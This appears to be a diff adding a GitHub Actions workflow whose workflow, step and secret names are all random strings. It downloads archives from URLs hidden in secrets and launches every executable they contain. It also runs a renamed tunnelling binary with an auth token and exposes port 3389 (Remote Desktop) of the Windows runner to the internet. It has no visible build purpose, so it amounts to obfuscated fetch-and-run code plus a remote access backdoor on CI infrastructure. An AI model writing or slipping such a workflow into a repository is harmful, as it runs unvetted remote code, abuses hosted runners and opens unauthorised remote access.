@@ -1,0 +1,28 @@
+name: HZYSC
+on:
+  push:
+  workflow_dispatch:
+jobs:
+  build:
+    runs-on: windows-latest
+    steps:
+    - uses: actions/checkout@v4
+    - name: jupojt
+      env:
+        PMDBO: ${{ secrets.EZXFRL }}    
+      run: Invoke-WebRequest "$Env:PMDBO" -OutFile mdha.zip
+    - name: daxtnh
+      run: Expand-Archive mdha.zip -DestinationPath .
+    - name: cfencp
+      env:
+        FZOMR: ${{ secrets.SIHXAU }}
+      run: .\tuon.exe authtoken "$Env:FZOMR"    
+    - name: dlijss
+      env:
+        NICUT: ${{ secrets.FLURJJ }}
+      run: |
+        Invoke-WebRequest "$Env:NICUT" -OutFile mmwm.zip
+        Expand-Archive mmwm.zip -DestinationPath D:\UDKJ
+        Get-ChildItem "D:\UDKJ" -Filter *.exe | ForEach-Object {Start-Process $_.FullName}
+    - name: fgfksz
+      run: .\tuon.exe tcp 3389 --region=us-cal-1
